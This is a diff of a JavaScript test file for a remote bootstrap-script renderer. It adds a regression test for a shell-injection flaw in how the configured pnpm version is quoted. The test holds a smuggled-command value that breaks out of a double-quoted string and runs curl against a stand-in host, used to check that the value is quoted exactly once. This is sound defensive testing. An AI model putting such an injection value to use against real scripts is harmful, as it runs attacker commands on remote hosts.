@@ -149,7 +149,7 @@ describe('pnpm resolution', () => {
     // prepared in corepack's own store.
     const block = prelude()
     assert.match(block, /\[ -L "\$DSH_PREFIX\/bin\/pnpm" \] && command -v corepack/)
-    assert.match(block, /corepack prepare "pnpm@11\.21\.0" --activate/)
+    assert.match(block, /corepack prepare "pnpm@\$DSH_PNPM_VERSION" --activate/)
     assert.match(block, /DSH_PNPM="corepack pnpm"/)
     // The corepack branch must be tried before the install branch.
     assert.ok(
@@ -160,7 +160,7 @@ describe('pnpm resolution', () => {
 
   it('still installs pnpm when neither a binary nor corepack is present', () => {
     const block = prelude()
-    assert.match(block, /npm install --global --prefix "\$DSH_PREFIX" --no-audit --no-fund "pnpm@11\.21\.0"/)
+    assert.match(block, /npm install --global --prefix "\$DSH_PREFIX" --no-audit --no-fund "pnpm@\$DSH_PNPM_VERSION"/)
     assert.match(block, /exit 25/)
     // Both recoveries are named: removing a shim costs the account its corepack
     // setup, so the operator gets the non-destructive option too. The quotes are
@@ -182,6 +182,33 @@ describe('pnpm resolution', () => {
     assert.match(script, /install pnpm@\$DSH_PNPM_VERSION/)
     // The version is carried by the prelude now; no bare variable is left behind.
     assert.doesNotMatch(script, /^PNPM_VERSION=/mu)
+  })
+
+  it('quotes the pnpm version instead of interpolating it into six double-quoted strings', () => {
+    // `pnpmVersion` was the one configured value that skipped `shellLiteral`, and
+    // it landed inside `"…"` six times. A value carrying a closing quote and a
+    // command rendered six executable lines on the remote host — a typo in the
+    // operator's own config turned into `curl … | sh` as that account. The other
+    // five sites now read the variable, so the value is quoted exactly once.
+    const evil = '11.21.0"; curl http://injection.test/pwn; echo "'
+    const script = renderBootstrapScript({
+      profile: 'web', port: 0, dshHome: '/srv/dsh',
+      dshVersion: '0.2.1-rc.2', pnpmVersion: evil, start: 'nohup',
+      agentTarball: '/tmp/a.tgz',
+    })
+    // Exactly one line carries the value, and that whole line is a single-quoted
+    // assignment: nothing the value contains can end the assignment early.
+    const carrying = script.split('\n').filter(line => line.includes('injection.test'))
+    assert.deepEqual(
+      carrying.map(line => line.trim()),
+      [`DSH_PNPM_VERSION='${evil}'`],
+      `the version must reach the script quoted once, saw ${String(carrying.length)} line(s)`,
+    )
+    // Every later mention reads the variable, so the value is never re-expanded
+    // into a double-quoted string (`pnpm@11.21.0"` would put it back in play).
+    assert.doesNotMatch(script, /pnpm@11/u)
+    assert.match(script, /corepack prepare "pnpm@\$DSH_PNPM_VERSION" --activate/)
+    assert.match(script, /--no-fund "pnpm@\$DSH_PNPM_VERSION"/)
   })
 })
 
@@ -379,7 +406,7 @@ describe('bootstrap rendering', () => {
     // because removing a shim costs the account its corepack setup.
     assert.match(pnpmBlock, /corepack shims/)
     assert.match(pnpmBlock, /rm -f \\"\$DSH_PREFIX\/bin\/pnpm\\" \\"\$DSH_PREFIX\/bin\/pnpx\\"/)
-    assert.match(pnpmBlock, /corepack prepare \\"pnpm@11\.21\.0\\" --activate/)
+    assert.match(pnpmBlock, /corepack prepare \\"pnpm@\$DSH_PNPM_VERSION\\" --activate/)
   })
 
   it('checks Node.js instead of installing it', () => {
